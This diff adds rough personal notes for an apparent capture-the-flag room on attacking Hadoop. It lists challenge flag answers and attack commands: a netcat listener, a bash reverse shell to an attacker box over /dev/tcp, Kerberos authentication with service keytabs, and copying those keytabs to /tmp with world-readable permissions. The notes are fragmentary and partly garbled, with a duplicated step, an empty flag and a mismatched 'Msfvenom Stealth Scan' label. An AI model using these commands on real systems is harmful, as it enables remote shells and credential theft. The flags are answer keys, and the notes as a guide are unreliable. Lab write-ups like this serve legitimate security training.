@@ -1,0 +1,48 @@
+--------------------------------------------------------------------------------
+Hacking Hadoop:
+--------------------------------------------------------------------------------
+Flag 3: THM{Now.We.Are.Talking.About.Distributed.Storage}
+
+Msfvenom Stealth Scan: 
+- Kerberos v5 
+------------------------------------------------------------------
+Flag 4: THM{}
+Flag 5: THM{Little.Kitty.Got.Its.Ball.Of.Yarn}
+------------------------------------------------------------------
+1. nc <LocalHost_AttackBox_IPv4_Address> 4445
+2. (i.)  sh-4/1$whoami
+   (ii.) kinit yarn/hadoop.docker.com@EXAMPLE.COM -k -V 
+    -t /etc/security/keytabs/yarn.service.keytab   
+   (iii.) "/bin/echo" '/bin/bash -i >& /dev/tcp/<AttackBox_IPv4_Address>/1337 0>&1' > /tmp/shell1.sh
+   (iv.) cd /usr/local/hadoop-<CurrentVersionNumberHere; Default=2.7.7>/bin
+   (v.) ls -al; 
+        ./hdfs dfs -ls "/";
+        ./hdfs dfs -touchz /tmp/first.txt;
+        ./hdfs dfs -ls "/tmp/";
+        whoami;
+------------------------------------------------------------------------------
+--------------------------------------------------------------------
+Flag 6: THM{Regional.Assistant.Manager}
+Flag 7: THM{Assistance.To.The.Regional.Manager}
+-------------------------------------------------------------------
+1. i. cp /etc/security/keytabs/nm.service.keytab /tmp
+   ii. cp /etc/security/keytabs/nm.service.keytab /tmp
+   iii. chmod 777 /tmp/nm.service.keytab
+2. i. cd /tmp/
+   ii. ls -al
+
+-------------------------------------------------------------------------
+Flag 8: THM{This.Has.Got.To.Be.The.Saddest.Root.Privesc.Ever}
+Flag 9: THM{Nothing.Can.Stop.You.Now}
+------------------------------------------------------------------------
+
+
+-------------------------------------------------------------------------
+Flag 10: THM{This.Just.Keeps.Getting.Sadder.And.Sadder}
+-----------------------------------------------------------------------
+
+          
+
+
+
+
